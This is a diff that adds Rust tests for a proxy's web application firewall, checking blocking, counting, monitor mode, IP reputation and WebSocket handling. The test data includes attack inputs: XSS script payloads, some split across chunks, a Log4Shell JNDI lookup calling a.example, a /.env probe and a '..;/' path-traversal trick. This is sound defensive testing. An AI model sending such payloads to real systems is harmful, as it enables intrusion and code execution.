@@ -245,6 +245,281 @@ async fn a_long_head_does_not_get_around_the_rules() -> Result<()> {
     Ok(())
 }
 
+// ─── The WAF ─────────────────────────────────────────────────────────────────
+
+const WAF: &str = "waf: {core: block, known-bad-inputs: block}";
+const SCRIPT: &str = "<script>alert(1)</script>";
+
+/// A request as a browser makes it.
+fn browse(line: &str, headers: &str, body: &str) -> String {
+    let start = format!("{line} HTTP/1.1\r\nHost: {SHOP}\r\nUser-Agent: Mozilla/5.0\r\n");
+    let length = match body {
+        "" => String::new(),
+        body => format!("Content-Length: {}\r\n", body.len()),
+    };
+    format!("{start}{headers}{length}\r\n{body}")
+}
+
+fn in_chunks(line: &str, chunks: &[&str]) -> String {
+    let mut request = browse(line, "Transfer-Encoding: chunked\r\n", "");
+    for chunk in chunks.iter().chain([&""]) {
+        request += &format!("{:x}\r\n{chunk}\r\n", chunk.len());
+    }
+    request
+}
+
+/// What the WAF refuses never gets to the site, whatever door it comes from,
+/// and what it lets in gets there as it was.
+#[tokio::test]
+async fn the_waf_stops_the_attacks_and_nothing_else() -> Result<()> {
+    let bench = Bench::start(&[("vhosts/shop.yml", WAF)]).await?;
+    let seen = bench.vhost("shop").await?;
+    let long = "a".repeat(8193);
+    let form = "Content-Type: application/x-www-form-urlencoded\r\n";
+    let attack = format!("q={SCRIPT}");
+    let attacks = [
+        (
+            browse("GET /?q=%3Cscript%3Ealert(1)", "", ""),
+            "CrossSiteScripting_QUERYARGUMENTS",
+        ),
+        (browse("GET /.env", "", ""), "ExploitablePaths_URIPATH"),
+        (get(SHOP, "/"), "NoUserAgent_HEADER"),
+        (
+            browse("GET /", "X-Api: ${jndi:ldap://a.example/x}\r\n", ""),
+            "Log4JRCE_HEADER",
+        ),
+        (
+            browse("GET /", &format!("Cookie: a={SCRIPT}\r\n"), ""),
+            "CrossSiteScripting_COOKIE",
+        ),
+        (browse("PROPFIND /", "", ""), "PROPFIND_METHOD"),
+        (browse("POST /", form, &attack), "CrossSiteScripting_BODY"),
+        (
+            in_chunks("POST /", &["q=<scr", "ipt>alert(1)</script>"]),
+            "CrossSiteScripting_BODY",
+        ),
+        (browse("POST /", form, &long), "SizeRestrictions_BODY"),
+        (
+            in_chunks("POST /", &[&long[..5000], &long[5000..]]),
+            "SizeRestrictions_BODY",
+        ),
+    ];
+    let most = "a".repeat(8192);
+    for door in DOORS {
+        for (request, rule) in &attacks {
+            let mut stream = bench.knock(ITALY, door, SHOP).await?;
+            let answer = ask(&mut stream, request).await?;
+            assert_eq!(answer.status, 403, "{door:?} {rule}");
+            assert!(closes(&mut stream).await);
+        }
+        assert_eq!(taken(&seen), [""; 0], "{door:?}: the site knows nothing");
+
+        // All on the same connection, and then an attack.
+        let mut stream = bench.knock(ITALY, door, SHOP).await?;
+        for (request, body) in [
+            (browse("GET /search?q=hello+world", "", ""), ""),
+            (browse("POST /", form, "q=hello+world"), "q=hello+world"),
+            (browse("POST /", "", &most), &most),
+            (in_chunks("POST /", &["hello", " ", "world"]), "hello world"),
+            (in_chunks("POST /", &[]), ""),
+            (browse("GET /", "", ""), ""),
+        ] {
+            let answer = ask(&mut stream, &request).await?;
+            assert_eq!(answer.status, 200, "{door:?} {request}");
+            assert!(answer.head.contains(&got(body.as_bytes())), "{door:?}");
+        }
+        assert_eq!(taken(&seen).len(), 6);
+        let last = ask(&mut stream, &browse("POST /", form, &attack)).await?;
+        assert_eq!(last.status, 403, "{door:?}");
+        assert!(closes(&mut stream).await);
+        assert_eq!(taken(&seen), [""; 0], "{door:?}");
+    }
+    for (_, rule) in &attacks {
+        let rows = bench.events(&format!("name=shop&text={rule}")).await?;
+        assert!(!rows.is_empty(), "{rule}");
+        for row in rows {
+            assert_eq!(row["rule"], *rule, "{row}");
+            assert_eq!(row["outcome"], "blocked", "{row}");
+            assert_eq!(row["ip"], ITALY, "{row}");
+            // Never what comes after the path.
+            let request = row["request"].as_str().context("request")?;
+            assert!(!request.contains("script"), "{row}");
+        }
+    }
+    Ok(())
+}
+
+/// `count` and `mode: monitor` are for looking before stopping anybody.
+#[tokio::test]
+async fn a_waf_can_count_before_it_blocks() -> Result<()> {
+    let bench = Bench::start(&[
+        ("vhosts/shop.yml", "waf: {core: count}"),
+        ("vhosts/chat.yml", "mode: monitor\nwaf: {core: block}"),
+    ])
+    .await?;
+    let (shop, chat) = (bench.vhost("shop").await?, bench.vhost("chat").await?);
+    for (label, seen, outcome) in [("shop", shop, "counted"), ("chat", chat, "would-block")] {
+        let host = format!("{label}.{DOMAIN}");
+        let mut stream = bench.knock(ITALY, Door::Https, &host).await?;
+        let line = format!("POST /?q={SCRIPT}");
+        for request in [
+            browse(&line, "", SCRIPT),
+            in_chunks(&line, &["<script>", "alert(1)</script>"]),
+        ] {
+            let request = request.replace(SHOP, &host);
+            let answer = ask(&mut stream, &request).await?;
+            assert_eq!(answer.status, 200, "{label}");
+            assert!(answer.head.contains(&got(SCRIPT.as_bytes())), "{label}");
+        }
+        assert_eq!(taken(&seen).len(), 2, "{label}");
+        for rule in [
+            "CrossSiteScripting_QUERYARGUMENTS",
+            "CrossSiteScripting_BODY",
+        ] {
+            let event = bench.event(&format!("name={label}&text={rule}")).await?;
+            assert_eq!(event["outcome"], outcome, "{event}");
+            assert_eq!(event["count"], 2, "{event}");
+            assert_eq!(event["request"], "POST /", "{event}");
+        }
+    }
+    Ok(())
+}
+
+/// Only what is looked at is held, and not for long.
+#[tokio::test]
+async fn bodies_that_are_long_or_slow_go_through() -> Result<()> {
+    let rules = "waf: {core: {action: block, rules: {SizeRestrictions_BODY: count}}}";
+    let bench = Bench::start(&[("vhosts/shop.yml", rules)]).await?;
+    let seen = bench.vhost("shop").await?;
+    let lots: String = (0..2_000_000)
+        .map(|n| char::from(b'a' + (n % 23) as u8))
+        .collect();
+    for door in DOORS {
+        let mut stream = bench.knock(ITALY, door, SHOP).await?;
+        for request in [
+            browse("PUT /file", "", &lots),
+            in_chunks(
+                "PUT /file",
+                &[&lots[..1], &lots[1..100_000], &lots[100_000..]],
+            ),
+        ] {
+            let answer = ask(&mut stream, &request).await?;
+            assert_eq!(answer.status, 200, "{door:?}");
+            assert!(answer.head.contains(&got(lots.as_bytes())), "{door:?}");
+        }
+        assert_eq!(taken(&seen).len(), 2);
+
+        // The site is told about a request that is slow to come,
+        for (end, status) in [("hello", 200), ("script>alert(1)</script>", 403)] {
+            let request = browse("POST /slow", "", &format!("q=<{end}"));
+            let (start, rest) = request.split_at(request.len() - end.len());
+            stream.write_all(start.as_bytes()).await?;
+            stream.flush().await?;
+            bench
+                .wait_for(|| async { Ok(seen.lock().unwrap().len() == 1) })
+                .await?;
+            assert_eq!(taken(&seen), ["POST /slow HTTP/1.1"]);
+            // but does not have it all before the WAF does.
+            assert_eq!(ask(&mut stream, rest).await?.status, status, "{door:?}");
+        }
+        assert!(closes(&mut stream).await);
+
+        // Whoever waits for a word of the site gets it.
+        let mut stream = bench.knock(ITALY, door, SHOP).await?;
+        let request = browse("POST /big", "Expect: 100-continue\r\n", SCRIPT);
+        let (head, body) = request.split_at(request.len() - SCRIPT.len());
+        stream.write_all(head.as_bytes()).await?;
+        stream.flush().await?;
+        let mut word = [0; 25];
+        stream.read_exact(&mut word).await?;
+        assert_eq!(&word, b"HTTP/1.1 100 Continue\r\n\r\n");
+        assert_eq!(ask(&mut stream, body).await?.status, 403, "{door:?}");
+        assert_eq!(taken(&seen).len(), 1);
+    }
+    Ok(())
+}
+
+/// The visitor, and not the proxy it comes through, is looked up in the lists;
+/// `except` leaves out who may do as it likes.
+#[tokio::test]
+async fn the_waf_knows_who_is_asking() -> Result<()> {
+    let rules = "waf:
+  core: block
+  ip-reputation: block
+  except: [7.7.7.0/24]
+paths:
+  - { path: /open, waf: { ip-reputation: disabled } }
+  - { path: /hooks, waf: { except: [any] } }";
+    let files = [
+        ("vhosts/shop.yml", rules),
+        (
+            "reputation/attackers.txt",
+            "# from somewhere\n5.6.7.8\n7.7.7.7\n",
+        ),
+    ];
+    let bench = Bench::start_with(&files, |setup| {
+        let config = setup.vhost.as_mut().expect("a vhost server");
+        config.trusted_proxies = serde_json::from_value(serde_json::json!([HOME])).unwrap();
+    })
+    .await?;
+    let seen = bench.vhost("shop").await?;
+    let mut allowed = 0;
+    for (from, ip, line, status) in [
+        (HOME, "5.6.7.8", "GET /", 403),
+        (HOME, "5.6.7.8", "GET /open", 200),
+        (HOME, "5.6.7.9", "GET /", 200),
+        (HOME, "5.6.7.9", "GET /open?q=<script>", 403),
+        (HOME, "7.7.7.7", "GET /", 200),
+        (HOME, "7.7.7.7", "GET /?q=<script>", 200),
+        (HOME, "5.6.7.8", "GET /hooks/1?q=<script>", 200),
+        // The strictest reading of a path counts.
+        (HOME, "5.6.7.8", "GET /hooks/..;/x", 403),
+        // Not a proxy: what it says is not believed.
+        (ITALY, "5.6.7.8", "GET /", 200),
+        (ITALY, "7.7.7.7", "GET /?q=<script>", 403),
+    ] {
+        let mut stream = bench.knock(from, Door::Http, SHOP).await?;
+        let request = browse(line, &format!("X-Forwarded-For: {ip}\r\n"), "");
+        let answer = ask(&mut stream, &request).await?;
+        assert_eq!(answer.status, status, "{from} {ip} {line}");
+        allowed += usize::from(status == 200);
+    }
+    assert_eq!(taken(&seen).len(), allowed);
+    let events = bench.events("text=AWSManagedIPReputationList").await?;
+    let mut refused: Vec<_> = events
+        .iter()
+        .filter_map(|one| Some((one["ip"].as_str()?, one["request"].as_str()?)))
+        .collect();
+    refused.sort();
+    let expected = [("5.6.7.8", "GET /"), ("5.6.7.8", "GET /hooks/..;/x")];
+    assert_eq!(refused, expected);
+    Ok(())
+}
+
+/// The frames of a WebSocket are not requests.
+#[tokio::test]
+async fn the_waf_does_not_look_into_a_websocket() -> Result<()> {
+    let bench = Bench::start(&[("vhosts/chat.yml", WAF)]).await?;
+    bench.vhost("chat").await?;
+    let request = |path: &str| {
+        let agent = "\r\nUser-Agent: x\r\n\r\n";
+        upgrade(CHAT, path).replace("\r\n\r\n", agent)
+    };
+    for door in DOORS {
+        let mut stream = bench.knock(ITALY, door, CHAT).await?;
+        let refused = ask(&mut stream, &request("/?q=<script>")).await?;
+        assert_eq!(refused.status, 403, "{door:?}");
+        let mut stream = bench.knock(ITALY, door, CHAT).await?;
+        assert_eq!(ask(&mut stream, &request("/")).await?.status, 101);
+        stream.write_all(SCRIPT.as_bytes()).await?;
+        stream.flush().await?;
+        let mut back = vec![0; SCRIPT.len()];
+        stream.read_exact(&mut back).await?;
+        assert_eq!(back, SCRIPT.as_bytes(), "{door:?}");
+    }
+    Ok(())
+}
+
 // ─── Public ports ────────────────────────────────────────────────────────────
 
 #[tokio::test]
